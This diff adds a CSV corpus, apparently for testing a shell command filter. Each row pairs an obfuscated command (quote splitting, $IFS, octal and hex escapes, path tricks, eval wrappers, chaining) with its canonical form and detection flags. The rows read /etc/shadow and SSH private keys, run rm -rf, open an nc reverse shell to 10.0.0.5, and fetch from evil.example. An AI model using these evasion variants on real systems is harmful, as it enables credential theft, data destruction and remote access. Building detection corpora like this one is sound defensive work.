@@ -1,0 +1,1832 @@
+id,label,techniques,sandbox_status,observable,L1_command_words,L2_full_argv,denied,variant,canonical
+v00001,1,quotes,ok,1,1,1,1,"""c""at /etc/shadow",cat /etc/shadow
+v00002,1,quotes,ok,1,1,1,1,c\at /etc/shadow,cat /etc/shadow
+v00003,1,quotes,ok,1,1,1,1,'c'at /etc/shadow,cat /etc/shadow
+v00004,1,ifs,ok,1,1,1,1,cat${IFS}$9/etc/shadow,cat /etc/shadow
+v00005,1,ifs,ok,1,1,1,1,cat${IFS}/etc/shadow,cat /etc/shadow
+v00006,1,empty,ok,1,1,1,1,ca$()t /etc/shadow,cat /etc/shadow
+v00007,1,empty,ok,1,1,1,1,c$()at /etc/shadow,cat /etc/shadow
+v00008,1,empty,ok,1,1,1,1,ca${9}t /etc/shadow,cat /etc/shadow
+v00009,1,ansi-c,ok,1,1,1,1,$'\143\141\164' /etc/shadow,cat /etc/shadow
+v00010,1,ansi-c,ok,1,1,1,1,$'\x63\x61\x74' /etc/shadow,cat /etc/shadow
+v00011,1,path,restricted,0,,,1,/usr/bin/../bin/cat /etc/shadow,/usr/bin/cat /etc/shadow
+v00012,1,path,restricted,0,,,1,/bin/cat /etc/shadow,/bin/cat /etc/shadow
+v00013,1,wrapper,ok,1,1,1,1,bash -c 'cat /etc/shadow',cat /etc/shadow
+v00014,1,wrapper,ok,1,1,1,1,sudo bash -c 'cat /etc/shadow',sudo cat /etc/shadow
+v00015,1,wrapper,ok,1,1,1,1,"bash -c 'sh -c '""'""'cat /etc/shadow'""'""''",cat /etc/shadow
+v00016,1,chain,ok,1,1,1,1,true; cat /etc/shadow,true; cat /etc/shadow
+v00017,1,chain,ok,1,1,1,1,echo ok | cat /etc/shadow,echo ok | cat /etc/shadow
+v00018,1,chain,ok,1,1,1,1,(cat /etc/shadow),(cat /etc/shadow)
+v00019,1,var,ok,1,1,0,1,c=cat; $c /etc/shadow,c=cat; $c /etc/shadow
+v00020,1,brace,ok,1,1,0,1,"{cat,/etc/shadow}","{cat,/etc/shadow}"
+v00021,1,subst,restricted,1,1,1,1,$(echo cat) /etc/shadow,$(echo cat) /etc/shadow
+v00022,1,subst,ok,1,1,0,1,$(printf '%s' cat) /etc/shadow,$(printf %s cat) /etc/shadow
+v00023,1,subst,restricted,1,1,1,1,`echo cat` /etc/shadow,`echo cat` /etc/shadow
+v00024,1,combo+chain+ansi-c,ok,0,,,1,$'\173' cat /etc/shadow; },{ cat /etc/shadow; }
+v00025,1,combo+chain+path+quotes,restricted,1,1,1,1,/bin/../bi''n/false || cat /etc/shadow,/bin/false || cat /etc/shadow
+v00026,1,combo+wrapper+chain+path,restricted,1,1,1,1,/bin/../bin/echo a; echo b; env FOO=1 cat /etc/shadow,/bin/echo a; echo b; env FOO=1 cat /etc/shadow
+v00027,1,combo+empty+chain,ok,1,1,1,1,echo ok | ca``t /etc/shadow,echo ok | cat /etc/shadow
+v00028,1,combo+ansi-c+ifs,ok,1,1,1,1,$'\143\141\164'${IFS}$9/etc/shadow,cat /etc/shadow
+v00029,1,combo+empty+path,restricted,0,,,1,//usr//bin/ca$@t /etc/shadow,/usr/bin/cat /etc/shadow
+v00030,1,quotes,ok,1,1,1,1,"c""""at /etc/passwd",cat /etc/passwd
+v00031,1,quotes,ok,1,1,1,1,ca\t /etc/passwd,cat /etc/passwd
+v00032,1,quotes,ok,1,1,1,1,ca''t /etc/passwd,cat /etc/passwd
+v00033,1,ifs,ok,1,1,1,1,cat${IFS}$9/etc/passwd,cat /etc/passwd
+v00034,1,ifs,ok,1,1,1,1,cat$IFS$9/etc/passwd,cat /etc/passwd
+v00035,1,empty,ok,1,1,1,1,ca$()t /etc/passwd,cat /etc/passwd
+v00036,1,empty,ok,1,1,1,1,c$*at /etc/passwd,cat /etc/passwd
+v00037,1,empty,ok,1,1,1,1,c$@at /etc/passwd,cat /etc/passwd
+v00038,1,ansi-c,ok,1,1,1,1,$'\143\141\164' /etc/passwd,cat /etc/passwd
+v00039,1,path,restricted,0,,,1,/usr/bin/cat /etc/passwd,/usr/bin/cat /etc/passwd
+v00040,1,path,restricted,0,,,1,//usr//bin/cat /etc/passwd,/usr/bin/cat /etc/passwd
+v00041,1,path,restricted,0,,,1,/usr/./bin/cat /etc/passwd,/usr/bin/cat /etc/passwd
+v00042,1,wrapper,ok,1,1,1,1,nohup cat /etc/passwd,nohup cat /etc/passwd
+v00043,1,wrapper,ok,1,1,1,1,"eval 'eval '""'""'cat /etc/passwd'""'""''",cat /etc/passwd
+v00044,1,chain,ok,1,1,1,1,cat /etc/passwd ; true,cat /etc/passwd ; true
+v00045,1,chain,ok,1,1,1,1,{ cat /etc/passwd; },{ cat /etc/passwd; }
+v00046,1,chain,ok,1,1,1,1,echo a; echo b; cat /etc/passwd,echo a; echo b; cat /etc/passwd
+v00047,1,var,ok,1,0,0,1,x=c; y=at; $x$y /etc/passwd,x=c; y=at; $x$y /etc/passwd
+v00048,1,var,ok,1,1,0,1,c=cat; $c /etc/passwd,c=cat; $c /etc/passwd
+v00049,1,brace,ok,1,1,0,1,"{cat,/etc/passwd}","{cat,/etc/passwd}"
+v00050,1,subst,ok,1,1,0,1,$(printf '%s' cat) /etc/passwd,$(printf %s cat) /etc/passwd
+v00051,1,subst,restricted,1,1,1,1,$(echo cat) /etc/passwd,$(echo cat) /etc/passwd
+v00052,1,combo+path+ansi-c,restricted,0,,,1,//usr//bin/cat /etc/passwd,/usr/bin/cat /etc/passwd
+v00053,1,combo+ansi-c+empty+quotes,ok,1,1,1,1,$'\143\141\164' /etc/passwd,cat /etc/passwd
+v00054,1,combo+ansi-c+path+quotes,restricted,0,,,1,/bin/../bin/$'\143\141\164' /etc/passwd,/bin/cat /etc/passwd
+v00055,1,combo+path+chain,restricted,0,,,1,true && /usr/bin/cat /etc/passwd,true && /usr/bin/cat /etc/passwd
+v00056,1,combo+quotes+wrapper+chain,ok,1,1,1,1,true; sudo -n c''at /etc/passwd,true; sudo -n cat /etc/passwd
+v00057,1,combo+ifs+empty+quotes,ok,1,1,1,1,cat$IFS$9/etc/passwd,cat /etc/passwd
+v00058,1,quotes,ok,1,1,1,1,ca''t ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00059,1,quotes,ok,1,1,1,1,"c""""at ~/.ssh/id_rsa",cat ~/.ssh/id_rsa
+v00060,1,quotes,ok,1,1,1,1,"""ca""t ~/.ssh/id_rsa",cat ~/.ssh/id_rsa
+v00061,1,ifs,ok,1,1,1,1,cat${IFS}~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00062,1,ifs,ok,1,1,1,1,cat$IFS$9~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00063,1,ifs,ok,1,1,1,1,cat${IFS}$9~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00064,1,empty,ok,1,1,1,1,ca$()t ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00065,1,empty,ok,1,1,1,1,c$@at ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00066,1,ansi-c,ok,1,1,1,1,$'\x63\x61\x74' ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00067,1,ansi-c,ok,1,1,1,1,$'\143\141\164' ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00068,1,path,restricted,0,,,1,/usr/bin/../bin/cat ~/.ssh/id_rsa,/usr/bin/cat ~/.ssh/id_rsa
+v00069,1,path,restricted,0,,,1,/bin/../bin/cat ~/.ssh/id_rsa,/bin/cat ~/.ssh/id_rsa
+v00070,1,path,restricted,0,,,1,/usr/./bin/cat ~/.ssh/id_rsa,/usr/bin/cat ~/.ssh/id_rsa
+v00071,1,wrapper,ok,1,1,1,1,sudo cat ~/.ssh/id_rsa,sudo cat ~/.ssh/id_rsa
+v00072,1,wrapper,ok,1,1,1,1,"eval 'eval '""'""'cat ~/.ssh/id_rsa'""'""''",cat ~/.ssh/id_rsa
+v00073,1,wrapper,ok,1,1,1,1,env FOO=1 cat ~/.ssh/id_rsa,env FOO=1 cat ~/.ssh/id_rsa
+v00074,1,chain,ok,1,1,1,1,true; cat ~/.ssh/id_rsa,true; cat ~/.ssh/id_rsa
+v00075,1,chain,ok,1,1,1,1,(cat ~/.ssh/id_rsa),(cat ~/.ssh/id_rsa)
+v00076,1,var,ok,1,0,0,1,x=ca; y=t; $x$y ~/.ssh/id_rsa,x=ca; y=t; $x$y ~/.ssh/id_rsa
+v00077,1,var,ok,1,0,0,1,x=c; y=at; $x$y ~/.ssh/id_rsa,x=c; y=at; $x$y ~/.ssh/id_rsa
+v00078,1,var,ok,1,1,0,1,c=cat; $c ~/.ssh/id_rsa,c=cat; $c ~/.ssh/id_rsa
+v00079,1,brace,ok,1,1,0,1,"{cat,~/.ssh/id_rsa}","{cat,~/.ssh/id_rsa}"
+v00080,1,subst,ok,1,1,0,1,$(printf '%s' cat) ~/.ssh/id_rsa,$(printf %s cat) ~/.ssh/id_rsa
+v00081,1,subst,restricted,1,1,1,1,`echo cat` ~/.ssh/id_rsa,`echo cat` ~/.ssh/id_rsa
+v00082,1,combo+ifs+path+quotes,ok,1,1,1,1,cat${IFS}$9~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00083,1,combo+wrapper+chain+ansi-c,ok,0,,,1,$'\x7b' bash -c 'cat ~/.ssh/id_rsa'; },{ bash -c cat ~/.ssh/id_rsa; }
+v00084,1,combo+quotes+empty,ok,1,1,1,1,c''at ~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00085,1,combo+empty+wrapper+ifs,ok,1,1,1,1,env${IFS}ca``t ~/.ssh/id_rsa,env cat ~/.ssh/id_rsa
+v00086,1,combo+path+ifs,restricted,0,,,1,/usr/./bin/cat${IFS}$9~/.ssh/id_rsa,/usr/bin/cat ~/.ssh/id_rsa
+v00087,1,combo+ansi-c+ifs,ok,1,1,1,1,$'\x63\x61\x74'${IFS}~/.ssh/id_rsa,cat ~/.ssh/id_rsa
+v00088,1,quotes,ok,1,1,1,0,"""r""m -rf /tmp/victim",rm -rf /tmp/victim
+v00089,1,quotes,ok,1,1,1,0,'r'm -rf /tmp/victim,rm -rf /tmp/victim
+v00090,1,ifs,ok,1,1,1,0,rm${IFS}$9-rf${IFS}$9/tmp/victim,rm -rf /tmp/victim
+v00091,1,ifs,ok,1,1,1,0,rm${IFS}-rf /tmp/victim,rm -rf /tmp/victim
+v00092,1,empty,ok,1,1,1,0,r$*m -rf /tmp/victim,rm -rf /tmp/victim
+v00093,1,empty,ok,1,1,1,0,r${9}m -rf /tmp/victim,rm -rf /tmp/victim
+v00094,1,ansi-c,ok,1,1,1,0,$'\x72\x6d' -rf /tmp/victim,rm -rf /tmp/victim
+v00095,1,path,restricted,0,,,0,//usr//bin/rm -rf /tmp/victim,/usr/bin/rm -rf /tmp/victim
+v00096,1,path,restricted,0,,,0,/usr/./bin/rm -rf /tmp/victim,/usr/bin/rm -rf /tmp/victim
+v00097,1,path,restricted,0,,,0,/usr/bin/../bin/rm -rf /tmp/victim,/usr/bin/rm -rf /tmp/victim
+v00098,1,wrapper,ok,1,1,1,0,sudo bash -c 'rm -rf /tmp/victim',sudo rm -rf /tmp/victim
+v00099,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'rm -rf /tmp/victim'""'""''",rm -rf /tmp/victim
+v00100,1,wrapper,ok,1,1,1,0,sudo -n rm -rf /tmp/victim,sudo -n rm -rf /tmp/victim
+v00101,1,chain,ok,1,1,1,0,echo a; echo b; rm -rf /tmp/victim,echo a; echo b; rm -rf /tmp/victim
+v00102,1,chain,ok,1,1,1,0,(rm -rf /tmp/victim),(rm -rf /tmp/victim)
+v00103,1,chain,ok,1,1,1,0,true && rm -rf /tmp/victim,true && rm -rf /tmp/victim
+v00104,1,var,ok,1,0,0,0,x=r; y=m; $x$y -rf /tmp/victim,x=r; y=m; $x$y -rf /tmp/victim
+v00105,1,brace,ok,1,1,0,0,"{rm,-rf,/tmp/victim}","{rm,-rf,/tmp/victim}"
+v00106,1,subst,ok,1,1,1,0,$(echo rm) -rf /tmp/victim,$(echo rm) -rf /tmp/victim
+v00107,1,subst,ok,1,1,1,0,`echo rm` -rf /tmp/victim,`echo rm` -rf /tmp/victim
+v00108,1,combo+empty+chain+wrapper,ok,1,1,1,0,"eval 'eval '""'""'(r${9}m -rf /tmp/victim)'""'""''",(rm -rf /tmp/victim)
+v00109,1,combo+ifs+path+wrapper,restricted,0,,,0,sh -c '//usr//bin/rm${IFS}-rf /tmp/victim',/usr/bin/rm -rf /tmp/victim
+v00110,1,combo+chain+ifs+wrapper,ok,1,1,1,0,env FOO=1 rm${IFS}-rf${IFS}/tmp/victim${IFS}&${IFS}wait,env FOO=1 rm -rf /tmp/victim & wait
+v00111,1,combo+path+chain,restricted,0,,,0,"true
+/usr/bin/rm -rf /tmp/victim",true;/usr/bin/rm -rf /tmp/victim
+v00112,1,combo+empty+chain,ok,1,1,1,0,echo a; echo b; r``m -rf /tmp/victim,echo a; echo b; rm -rf /tmp/victim
+v00113,1,combo+ansi-c+empty,ok,1,1,1,0,$'\x72\x6d' -rf /tmp/victim,rm -rf /tmp/victim
+v00114,1,quotes,ok,1,1,1,0,r\m -rf /var/www,rm -rf /var/www
+v00115,1,quotes,ok,1,1,1,0,"""r""m -rf /var/www",rm -rf /var/www
+v00116,1,quotes,ok,1,1,1,0,r''m -rf /var/www,rm -rf /var/www
+v00117,1,ifs,ok,1,1,1,0,rm${IFS}$9-rf /var/www,rm -rf /var/www
+v00118,1,ifs,ok,1,1,1,0,rm${IFS}-rf /var/www,rm -rf /var/www
+v00119,1,ifs,ok,1,1,1,0,rm$IFS$9-rf /var/www,rm -rf /var/www
+v00120,1,empty,ok,1,1,1,0,r$()m -rf /var/www,rm -rf /var/www
+v00121,1,empty,ok,1,1,1,0,r$*m -rf /var/www,rm -rf /var/www
+v00122,1,ansi-c,ok,1,1,1,0,$'\162\155' -rf /var/www,rm -rf /var/www
+v00123,1,ansi-c,ok,1,1,1,0,$'\x72\x6d' -rf /var/www,rm -rf /var/www
+v00124,1,path,restricted,0,,,0,//usr//bin/rm -rf /var/www,/usr/bin/rm -rf /var/www
+v00125,1,path,restricted,0,,,0,/usr/./bin/rm -rf /var/www,/usr/bin/rm -rf /var/www
+v00126,1,path,restricted,0,,,0,/usr/bin/../bin/rm -rf /var/www,/usr/bin/rm -rf /var/www
+v00127,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'rm -rf /var/www'""'""''",rm -rf /var/www
+v00128,1,wrapper,ok,1,1,1,0,env rm -rf /var/www,env rm -rf /var/www
+v00129,1,wrapper,ok,1,1,1,0,timeout 5 rm -rf /var/www,timeout 5 rm -rf /var/www
+v00130,1,chain,ok,1,1,1,0,rm -rf /var/www ; true,rm -rf /var/www ; true
+v00131,1,chain,ok,1,1,1,0,rm -rf /var/www & wait,rm -rf /var/www & wait
+v00132,1,chain,ok,1,1,1,0,true && rm -rf /var/www,true && rm -rf /var/www
+v00133,1,var,ok,1,1,0,0,c=rm; $c -rf /var/www,c=rm; $c -rf /var/www
+v00134,1,var,ok,1,0,0,0,x=r; y=m; $x$y -rf /var/www,x=r; y=m; $x$y -rf /var/www
+v00135,1,brace,ok,1,1,0,0,"{rm,-rf,/var/www}","{rm,-rf,/var/www}"
+v00136,1,subst,ok,1,1,1,0,$(echo rm) -rf /var/www,$(echo rm) -rf /var/www
+v00137,1,combo+ansi-c+quotes+wrapper,ok,1,1,1,0,"eval 'eval '""'""'$'""'""'""'""'""'""'""'""'\162\155'""'""'""'""'""'""'""'""' -rf /var/www'""'""''",rm -rf /var/www
+v00138,1,combo+quotes+empty+ifs,ok,1,1,1,0,r\m${IFS}$9-rf /var/www,rm -rf /var/www
+v00139,1,combo+empty+ifs,ok,1,1,1,0,r${9}m${IFS}-rf${IFS}/var/www,rm -rf /var/www
+v00140,1,combo+chain+ansi-c,ok,1,1,1,0,$'\164\162\165\145' && rm -rf /var/www,true && rm -rf /var/www
+v00141,1,combo+ifs+ansi-c+empty,ok,1,1,1,0,rm${IFS}-rf /var/www,rm -rf /var/www
+v00142,1,combo+chain+path+empty,ok,0,,,0,/usr``/bin/../bin/(rm -rf /var/www),/usr/bin/(rm -rf /var/www)
+v00143,1,quotes,ok,1,1,1,1,"n""""c -e /bin/sh 10.0.0.5 4444",nc -e /bin/sh 10.0.0.5 4444
+v00144,1,quotes,ok,1,1,1,1,n''c -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00145,1,quotes,ok,1,1,1,1,'n'c -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00146,1,ifs,ok,1,1,1,1,nc${IFS}-e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00147,1,ifs,ok,1,1,1,1,nc${IFS}-e${IFS}/bin/sh${IFS}10.0.0.5${IFS}4444,nc -e /bin/sh 10.0.0.5 4444
+v00148,1,empty,ok,1,1,1,1,n${9}c -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00149,1,empty,ok,1,1,1,1,n$()c -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00150,1,empty,ok,1,1,1,1,n$@c -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00151,1,ansi-c,ok,1,1,1,1,$'\156\143' -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00152,1,ansi-c,ok,1,1,1,1,$'\x6e\x63' -e /bin/sh 10.0.0.5 4444,nc -e /bin/sh 10.0.0.5 4444
+v00153,1,path,restricted,0,,,1,/bin/../bin/nc -e /bin/sh 10.0.0.5 4444,/bin/nc -e /bin/sh 10.0.0.5 4444
+v00154,1,path,restricted,0,,,1,/usr/bin/nc -e /bin/sh 10.0.0.5 4444,/usr/bin/nc -e /bin/sh 10.0.0.5 4444
+v00155,1,wrapper,ok,1,1,1,1,eval 'nc -e /bin/sh 10.0.0.5 4444',nc -e /bin/sh 10.0.0.5 4444
+v00156,1,wrapper,ok,1,1,1,1,nohup nc -e /bin/sh 10.0.0.5 4444,nohup nc -e /bin/sh 10.0.0.5 4444
+v00157,1,chain,ok,1,1,1,1,{ nc -e /bin/sh 10.0.0.5 4444; },{ nc -e /bin/sh 10.0.0.5 4444; }
+v00158,1,chain,ok,1,1,1,1,true && nc -e /bin/sh 10.0.0.5 4444,true && nc -e /bin/sh 10.0.0.5 4444
+v00159,1,chain,ok,1,1,1,1,echo a; echo b; nc -e /bin/sh 10.0.0.5 4444,echo a; echo b; nc -e /bin/sh 10.0.0.5 4444
+v00160,1,var,ok,1,0,0,0,x=n; y=c; $x$y -e /bin/sh 10.0.0.5 4444,x=n; y=c; $x$y -e /bin/sh 10.0.0.5 4444
+v00161,1,var,ok,1,1,0,0,c=nc; $c -e /bin/sh 10.0.0.5 4444,c=nc; $c -e /bin/sh 10.0.0.5 4444
+v00162,1,brace,ok,1,1,0,0,"{nc,-e,/bin/sh,10.0.0.5,4444}","{nc,-e,/bin/sh,10.0.0.5,4444}"
+v00163,1,subst,ok,1,1,1,0,`echo nc` -e /bin/sh 10.0.0.5 4444,`echo nc` -e /bin/sh 10.0.0.5 4444
+v00164,1,combo+ifs+empty,ok,1,1,1,1,nc${IFS}$9-e${IFS}$9/bin/sh${IFS}$910.0.0.5${IFS}$94444,nc -e /bin/sh 10.0.0.5 4444
+v00165,1,combo+wrapper+chain,ok,1,1,1,1,{ sudo nc -e /bin/sh 10.0.0.5 4444; },{ sudo nc -e /bin/sh 10.0.0.5 4444; }
+v00166,1,combo+wrapper+ansi-c,ok,1,1,1,1,$'\145\156\166' FOO=1 nc -e /bin/sh 10.0.0.5 4444,env FOO=1 nc -e /bin/sh 10.0.0.5 4444
+v00167,1,combo+chain+path+ansi-c,restricted,1,1,1,1,//usr//bin/true; nc -e /bin/sh 10.0.0.5 4444,/usr/bin/true; nc -e /bin/sh 10.0.0.5 4444
+v00168,1,combo+ifs+empty+ansi-c,ok,1,1,1,1,nc${IFS}-e${IFS}/bin/sh${IFS}10.0.0.5${IFS}4444,nc -e /bin/sh 10.0.0.5 4444
+v00169,1,combo+path+quotes+wrapper,restricted,0,,,1,"eval '""/bin/.""./bin/nc -e /bin/sh 10.0.0.5 4444'",/bin/nc -e /bin/sh 10.0.0.5 4444
+v00170,1,quotes,ok,1,1,1,0,"n""""c 10.0.0.5 4444",nc 10.0.0.5 4444
+v00171,1,quotes,ok,1,1,1,0,n\c 10.0.0.5 4444,nc 10.0.0.5 4444
+v00172,1,quotes,ok,1,1,1,0,"""n""c 10.0.0.5 4444",nc 10.0.0.5 4444
+v00173,1,ifs,ok,1,1,1,0,nc${IFS}$910.0.0.5 4444,nc 10.0.0.5 4444
+v00174,1,ifs,ok,1,1,1,0,nc${IFS}10.0.0.5 4444,nc 10.0.0.5 4444
+v00175,1,empty,ok,1,1,1,0,n``c 10.0.0.5 4444,nc 10.0.0.5 4444
+v00176,1,empty,ok,1,1,1,0,n$()c 10.0.0.5 4444,nc 10.0.0.5 4444
+v00177,1,empty,ok,1,1,1,0,n$*c 10.0.0.5 4444,nc 10.0.0.5 4444
+v00178,1,ansi-c,ok,1,1,1,0,$'\x6e\x63' 10.0.0.5 4444,nc 10.0.0.5 4444
+v00179,1,ansi-c,ok,1,1,1,0,$'\156\143' 10.0.0.5 4444,nc 10.0.0.5 4444
+v00180,1,path,restricted,0,,,0,/bin/../bin/nc 10.0.0.5 4444,/bin/nc 10.0.0.5 4444
+v00181,1,path,restricted,0,,,0,//usr//bin/nc 10.0.0.5 4444,/usr/bin/nc 10.0.0.5 4444
+v00182,1,path,restricted,0,,,0,/usr/bin/../bin/nc 10.0.0.5 4444,/usr/bin/nc 10.0.0.5 4444
+v00183,1,wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'nc 10.0.0.5 4444'""'""''",nc 10.0.0.5 4444
+v00184,1,wrapper,ok,1,1,1,0,"eval 'eval '""'""'nc 10.0.0.5 4444'""'""''",nc 10.0.0.5 4444
+v00185,1,wrapper,ok,1,1,1,0,timeout 5 nc 10.0.0.5 4444,timeout 5 nc 10.0.0.5 4444
+v00186,1,chain,ok,1,1,1,0,{ nc 10.0.0.5 4444; },{ nc 10.0.0.5 4444; }
+v00187,1,chain,ok,1,1,1,0,(nc 10.0.0.5 4444),(nc 10.0.0.5 4444)
+v00188,1,chain,ok,1,1,1,0,true; nc 10.0.0.5 4444,true; nc 10.0.0.5 4444
+v00189,1,var,ok,1,1,0,0,c=nc; $c 10.0.0.5 4444,c=nc; $c 10.0.0.5 4444
+v00190,1,var,ok,1,0,0,0,x=n; y=c; $x$y 10.0.0.5 4444,x=n; y=c; $x$y 10.0.0.5 4444
+v00191,1,brace,ok,1,1,0,0,"{nc,10.0.0.5,4444}","{nc,10.0.0.5,4444}"
+v00192,1,subst,ok,1,1,1,0,`echo nc` 10.0.0.5 4444,`echo nc` 10.0.0.5 4444
+v00193,1,subst,ok,1,1,1,0,$(echo nc) 10.0.0.5 4444,$(echo nc) 10.0.0.5 4444
+v00194,1,combo+ifs+wrapper+ansi-c,ok,1,1,1,0,$'\163\150' -c 'nc$IFS$910.0.0.5 4444',nc 10.0.0.5 4444
+v00195,1,combo+ifs+chain+empty,ok,1,1,1,0,"true
+nc${IFS}$910.0.0.5 4444",true;nc 10.0.0.5 4444
+v00196,1,combo+ansi-c+wrapper,ok,1,1,1,0,"sudo bash -c '$'""'""'\x6e\x63'""'""' 10.0.0.5 4444'",sudo nc 10.0.0.5 4444
+v00197,1,combo+ansi-c+path+ifs,restricted,0,,,0,/bin/$'\156\143'$IFS$910.0.0.5$IFS$94444,/bin/nc 10.0.0.5 4444
+v00198,1,combo+wrapper+quotes+empty,ok,1,1,1,0,"t""""imeout 5 nc 10.0.0.5 4444",timeout 5 nc 10.0.0.5 4444
+v00199,1,combo+ansi-c+ifs,ok,1,1,1,0,$'\156\143'${IFS}$910.0.0.5${IFS}$94444,nc 10.0.0.5 4444
+v00200,1,quotes,ok,1,1,1,0,'cu'rl http://evil.example/x.sh,curl http://evil.example/x.sh
+v00201,1,quotes,ok,1,1,1,0,c\url http://evil.example/x.sh,curl http://evil.example/x.sh
+v00202,1,quotes,ok,1,1,1,0,"cu""""rl http://evil.example/x.sh",curl http://evil.example/x.sh
+v00203,1,ifs,ok,1,1,1,0,curl$IFS$9http://evil.example/x.sh,curl http://evil.example/x.sh
+v00204,1,ifs,ok,1,1,1,0,curl${IFS}http://evil.example/x.sh,curl http://evil.example/x.sh
+v00205,1,empty,ok,1,1,1,0,c$()url http://evil.example/x.sh,curl http://evil.example/x.sh
+v00206,1,empty,ok,1,1,1,0,cu${9}rl http://evil.example/x.sh,curl http://evil.example/x.sh
+v00207,1,ansi-c,ok,1,1,1,0,$'\143\165\162\154' http://evil.example/x.sh,curl http://evil.example/x.sh
+v00208,1,ansi-c,ok,1,1,1,0,$'\x63\x75\x72\x6c' http://evil.example/x.sh,curl http://evil.example/x.sh
+v00209,1,path,restricted,0,,,0,//usr//bin/curl http://evil.example/x.sh,/usr/bin/curl http://evil.example/x.sh
+v00210,1,path,restricted,0,,,0,/usr/./bin/curl http://evil.example/x.sh,/usr/bin/curl http://evil.example/x.sh
+v00211,1,path,restricted,0,,,0,/bin/curl http://evil.example/x.sh,/bin/curl http://evil.example/x.sh
+v00212,1,wrapper,ok,1,1,1,0,bash -c 'curl http://evil.example/x.sh',curl http://evil.example/x.sh
+v00213,1,wrapper,ok,1,1,1,0,sudo bash -c 'curl http://evil.example/x.sh',sudo curl http://evil.example/x.sh
+v00214,1,wrapper,ok,1,1,1,0,"eval 'eval '""'""'curl http://evil.example/x.sh'""'""''",curl http://evil.example/x.sh
+v00215,1,chain,ok,1,1,1,0,(curl http://evil.example/x.sh),(curl http://evil.example/x.sh)
+v00216,1,chain,ok,1,1,1,0,{ curl http://evil.example/x.sh; },{ curl http://evil.example/x.sh; }
+v00217,1,var,ok,1,0,0,0,x=c; y=url; $x$y http://evil.example/x.sh,x=c; y=url; $x$y http://evil.example/x.sh
+v00218,1,var,ok,1,0,0,0,x=cur; y=l; $x$y http://evil.example/x.sh,x=cur; y=l; $x$y http://evil.example/x.sh
+v00219,1,var,ok,1,1,0,0,c=curl; $c http://evil.example/x.sh,c=curl; $c http://evil.example/x.sh
+v00220,1,brace,ok,1,1,0,0,"{curl,http://evil.example/x.sh}","{curl,http://evil.example/x.sh}"
+v00221,1,subst,restricted,1,1,1,0,$(echo curl) http://evil.example/x.sh,$(echo curl) http://evil.example/x.sh
+v00222,1,subst,restricted,1,1,1,0,`echo curl` http://evil.example/x.sh,`echo curl` http://evil.example/x.sh
+v00223,1,combo+path+empty,restricted,0,,,0,//usr//$@bin/curl http://evil.example/x.sh,/usr/bin/curl http://evil.example/x.sh
+v00224,1,combo+path+ansi-c,restricted,0,,,0,/usr/bin/curl http://evil.example/x.sh,/usr/bin/curl http://evil.example/x.sh
+v00225,1,combo+chain+quotes+wrapper,ok,1,1,1,0,"bash -c 'sh -c '""'""'tru'""'""'""'""'""'""'""'""''""'""'""'""'""'""'""'""'e && curl http://evil.example/x.sh'""'""''",true && curl http://evil.example/x.sh
+v00226,1,combo+wrapper+chain+ifs,ok,1,1,1,0,echo${IFS}$9a;${IFS}$9echo${IFS}$9b;${IFS}$9sh${IFS}$9-c${IFS}$9'curl${IFS}$9http://evil.example/x.sh',echo a; echo b; curl http://evil.example/x.sh
+v00227,1,combo+ansi-c+path+empty,restricted,0,,,0,/usr/bin/../bin/$'\143\165\162\154' http://evil.example/x.sh,/usr/bin/curl http://evil.example/x.sh
+v00228,1,combo+quotes+ansi-c,ok,1,1,1,0,'cur'l http://evil.example/x.sh,curl http://evil.example/x.sh
+v00229,1,quotes,ok,1,1,1,0,wg\et http://evil.example/x,wget http://evil.example/x
+v00230,1,quotes,ok,1,1,1,0,'wge't http://evil.example/x,wget http://evil.example/x
+v00231,1,quotes,ok,1,1,1,0,"""wg""et http://evil.example/x",wget http://evil.example/x
+v00232,1,ifs,ok,1,1,1,0,wget${IFS}$9http://evil.example/x,wget http://evil.example/x
+v00233,1,ifs,ok,1,1,1,0,wget$IFS$9http://evil.example/x,wget http://evil.example/x
+v00234,1,empty,ok,1,1,1,0,wg$()et http://evil.example/x,wget http://evil.example/x
+v00235,1,empty,ok,1,1,1,0,wge$()t http://evil.example/x,wget http://evil.example/x
+v00236,1,ansi-c,ok,1,1,1,0,$'\167\147\145\164' http://evil.example/x,wget http://evil.example/x
+v00237,1,ansi-c,ok,1,1,1,0,$'\x77\x67\x65\x74' http://evil.example/x,wget http://evil.example/x
+v00238,1,path,restricted,0,,,0,/usr/./bin/wget http://evil.example/x,/usr/bin/wget http://evil.example/x
+v00239,1,path,restricted,0,,,0,//usr//bin/wget http://evil.example/x,/usr/bin/wget http://evil.example/x
+v00240,1,path,restricted,0,,,0,/bin/../bin/wget http://evil.example/x,/bin/wget http://evil.example/x
+v00241,1,wrapper,ok,1,1,1,0,timeout 5 wget http://evil.example/x,timeout 5 wget http://evil.example/x
+v00242,1,wrapper,ok,1,1,1,0,env wget http://evil.example/x,env wget http://evil.example/x
+v00243,1,chain,ok,1,1,1,0,false || wget http://evil.example/x,false || wget http://evil.example/x
+v00244,1,chain,ok,1,1,1,0,wget http://evil.example/x ; true,wget http://evil.example/x ; true
+v00245,1,chain,ok,1,1,1,0,"true
+wget http://evil.example/x",true;wget http://evil.example/x
+v00246,1,var,ok,1,1,0,0,c=wget; $c http://evil.example/x,c=wget; $c http://evil.example/x
